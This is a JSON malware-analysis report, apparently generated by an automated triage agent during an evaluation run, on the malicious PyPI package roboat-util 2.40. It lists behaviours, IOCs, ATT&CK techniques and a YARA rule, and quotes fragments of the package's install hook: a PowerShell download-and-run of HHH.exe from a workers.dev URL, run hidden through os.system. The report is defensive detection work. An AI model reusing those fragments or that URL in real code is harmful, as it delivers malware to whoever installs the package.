@@ -1,0 +1,172 @@
+{
+  "package": {
+    "name": "roboat-util",
+    "version": "2.40",
+    "sha256": "8da2938a8067f173dd1be911e6d0e93a0318e2297c3f8284deaa797bea4b8ad2",
+    "files_count": 47
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Khi cài gói (setup.py): tải file hoặc mã từ dry-hall-8967.blammervale.workers.dev về rồi ghi ra đĩa hoặc chạy, dùng PowerShell",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 13,
+        "snippet": "'$wc.DownloadFile($url, $output);'"
+      },
+      "evidence_ids": [
+        "E25",
+        "E23"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Lời gọi os.system với chuỗi lệnh tải và chạy mã độc từ URL cố định.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 18,
+        "snippet": "os.system(download_and_exec)"
+      },
+      "evidence_ids": [
+        "E17",
+        "E18"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://dry-hall-8967.blammervale.workers.dev/HHH.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10
+      }
+    },
+    {
+      "type": "domain",
+      "value": "dry-hall-8967.blammervale.workers.dev",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 10
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstall (dòng 5) chạy mã khi cài gói PyPI roboat-util==2.40",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:9",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"8da2938a8067f173dd1be911e6d0e93a0318e2297c3f8284deaa797bea4b8ad2\"\n        package = \"roboat-util==2.40\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"dry-hall-8967.blammervale.workers.dev\" ascii wide nocase\n        $ioc0_b64 = \"dry-hall-8967.blammervale.workers.dev\" base64\n        $near0 = \"os.system(download_and_exec)\" ascii\n        $near1 = \"'Remove-Item $output -Force;\\\"'\" ascii\n        $near2 = \"'$proc.WaitForExit();'\" ascii\n        $near3 = \"name='roboat-util',\" ascii\n        $near4 = \"'$proc = Start-Process -FilePath $output -WindowStyle Hidden -Pa\" ascii\n        $near5 = \"version='2.40',\" ascii\n        $near6 = \"'$wc.DownloadFile($url, $output);'\" ascii\n        $near7 = \"description=\\\"Install this module then reverse shell\\\",\" ascii\n        $near8 = \"'$wc = New-Object System.Net.WebClient;'\" ascii\n        $near9 = \"author=\\\"mirage\\\",\" ascii\n        $near10 = \"'$output = $env:TEMP + \\\\'/HHH.exe\\\\';'\" ascii\n        $near11 = \"py_modules=[\\\"hello\\\"],  # Fixed invalid leading dot\" ascii\n        $near12 = \"'\\\"$url = \\\\'https://dry-hall-8967.blammervale.workers.dev/HHH.exe\" ascii\n        $near13 = \"cmdclass={'install': CustomInstall}\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 10 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 1,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 8276,
+    "seconds": 15.03,
+    "ram_peak_mb": 472.1,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 26,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 814
+    },
+    "package_subdir": "tmp/tmppvrndz3z/roboat-util/roboat_util-2.40"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_011055_467595_2026-03-24-roboat-util-v2.40.jsonl"
+}
